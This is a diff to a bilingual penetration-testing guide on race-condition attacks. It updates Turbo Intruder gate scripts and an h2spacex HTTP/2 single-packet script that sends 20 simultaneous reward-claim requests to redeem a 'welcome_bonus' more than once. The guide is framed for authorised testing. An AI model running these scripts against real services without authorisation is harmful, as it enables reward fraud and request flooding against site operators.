@@ -224,12 +224,12 @@ async def single_packet_attack():
 asyncio.run(single_packet_attack())
 ```
 
-### 3.2 Turbo Intruder（Burp 插件）
+### 3.2 ARTEX `race_engine` 与 Turbo Intruder
+
+> 优先使用平台原生 **`race_engine`**（内置 HTTP/2 单包同步与 HTTP/1.1 Last-Byte 同步，并发数按目标 `ProgramProfile` / 窗口大小传入）；手工在 Burp 中复现时可用 Turbo Intruder `gate` 模式：
 
 ```python
-# Burp → Extender → BApp Store → Turbo Intruder
-
-# 脚本示例（在 Turbo Intruder 中使用）
+# Burp Turbo Intruder 脚本示例（按目标窗口与 ProgramProfile 调整请求数）
 def queueRequests(target, wordlists):
     engine = RequestEngine(endpoint=target.endpoint,
                           concurrentConnections=1,
@@ -237,9 +237,9 @@ def queueRequests(target, wordlists):
                           pipeline=False)
     
     for i in range(50):
-        engine.queue(target.req)
+        engine.queue(target.req, gate='race1')
     
-    engine.start()
+    engine.openGate('race1')
 
 def handleResponse(req, interesting):
     table.add(req)
@@ -537,11 +537,11 @@ else:
 
 ---
 
-## 九、注意事项
+## 八、注意事项
 
-1. **测试范围**: 只在自己的测试账号上测试，不要影响其他用户
-2. **测试强度**: 并发数不要过大（建议 ≤ 50），避免 DoS
-3. **数据恢复**: 测试后检查账户状态，如有异常及时报告
+1. **测试范围**: 优先在自有测试账号或 RoE 授权范围内验证，避免干扰其他真实用户
+2. **测试强度**: 并发度与批次大小根据目标时间窗口与 `ProgramProfile` / RoE 设定（优先使用 HTTP/2 单包或平台 `race_engine` 以更少请求命中更窄窗口，防止无意义洪泛 DoS）
+3. **数据恢复**: 测试后检查账户状态，如有异常及时记录并报告
 4. **PoC 证据**: 保存测试前后的余额/积分截图，以及所有请求响应
 
 ---
@@ -736,12 +736,13 @@ x-request: %s
 
 Turbo Intruder replaces `%s` per request when paired with a wordlist (or other payload source) — keep this header on the **base request** in Repeater before sending to Turbo Intruder. Case-insensitive for HTTP; use a consistent name for log grep.
 
-### 5.2 Template 2 — Multi-endpoint, same gate
+### 5.2 Template 2 — Multi-endpoint, same gate (sample gate count; adjust per `ProgramProfile` / target window)
 
-**Pattern**: One **POST** to **target-1** (state change) plus **many GETs** to **target-2** (read side) released together to widen the TOCTOU window observation.
+**Pattern**: One **POST** to **target-1** (state change) plus concurrent **GETs** to **target-2** (read side) released together to widen the TOCTOU window observation.
 
 ```python
 def queueRequests(target, wordlists):
+    # 示例并发度按目标窗口与 ProgramProfile/RoE 动态调整
     engine = RequestEngine(endpoint=target.endpoint,
                            concurrentConnections=30,
                            requestsPerConnection=30,
@@ -778,9 +779,10 @@ Adjust hosts/paths by duplicating `RequestEngine` instances if endpoints differ 
 
 | Tool | Role |
 |------|------|
+| **ARTEX `race_engine`** | Native HTTP/2 single-packet & HTTP/1.1 last-byte concurrency engine (preferred inside ARTEX). |
 | [PortSwigger/turbo-intruder](https://github.com/PortSwigger/turbo-intruder) | High-concurrency replay, **gates**, scripting in Burp. |
 | [JavanXD/Raceocat](https://github.com/JavanXD/Raceocat) | Race-focused HTTP client patterns (verify compatibility with your stack). |
-| [nxenon/h2spacex](https://github.com/nxenon/h2spacex) | HTTP/2 low-level / single-packet style experimentation (use responsibly, authorized targets only). |
+| [nxenon/h2spacex](https://github.com/nxenon/h2spacex) | HTTP/2 low-level / single-packet style experimentation (authorized targets only). |
 | **Burp Suite — Repeater** | **Send group (parallel)** / **single-packet attack** for multi-request synchronization. |
 
 ---
@@ -866,7 +868,9 @@ First-to-last request dispatch gap: **< 100 μs** on modern servers — orders o
 | Server dispatch gap | < 100 μs | 1–5 ms typical |
 | Practical limit | ~20–30 requests per MTU | Limited by connection setup |
 
-### 9.4 Practical Execution with h2spacex
+### 9.4 Practical Execution with ARTEX `race_engine` / `h2spacex`
+
+Prefer ARTEX's built-in `race_engine` (HTTP/2 single-packet & HTTP/1.1 last-byte modes, configured by `ProgramProfile` concurrency). For standalone raw H2 framing with `h2spacex` (adjust batch size `N` to MTU & target window):
 
 ```python
 import h2spacex
@@ -876,8 +880,9 @@ h2_conn = h2spacex.H2OnTCPSocket(
     port_number=443
 )
 
+batch_size = 20  # Tune to MSS/MTU (~20-30 small H+D frames per packet) and ProgramProfile
 headers_list = []
-for i in range(20):
+for i in range(batch_size):
     headers_list.append([
         (':method', 'POST'),
         (':path', '/api/v1/rewards/claim'),
@@ -891,7 +896,7 @@ h2_conn.setup_connection()
 h2_conn.send_ping_frame()
 h2_conn.send_multiple_requests_at_once(
     headers_list,
-    body_list=[b'{"reward_id":"welcome_bonus"}'] * 20
+    body_list=[b'{"reward_id":"welcome_bonus"}'] * batch_size
 )
 responses = h2_conn.read_multiple_responses()
 ```
